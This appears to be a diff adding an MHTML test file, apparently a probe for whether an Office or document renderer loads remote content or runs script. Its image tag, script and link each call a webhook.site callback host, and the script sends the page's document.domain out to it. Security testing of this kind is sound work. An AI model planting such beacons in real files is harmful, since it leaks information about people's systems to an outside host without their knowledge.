@@ -1,0 +1,15 @@
+From: test@test
+Subject: GRCE MHTML Test OFFICE_1797961345
+MIME-Version: 1.0
+Content-Type: multipart/related; boundary="GRCE_BOUNDARY"
+
+--GRCE_BOUNDARY
+Content-Type: text/html
+
+<html><body>
+<img src="https://webhook.site/db27b173-81b2-464d-977b-fef30b175ad2/mhtml_img_OFFICE_1797961345" />
+<script>fetch("https://webhook.site/db27b173-81b2-464d-977b-fef30b175ad2/mhtml_js_OFFICE_1797961345_"+document.domain)</script>
+<a href="https://webhook.site/db27b173-81b2-464d-977b-fef30b175ad2/mhtml_link_OFFICE_1797961345">link</a>
+GRCE MHTML marker OFFICE_1797961345
+</body></html>
+--GRCE_BOUNDARY--
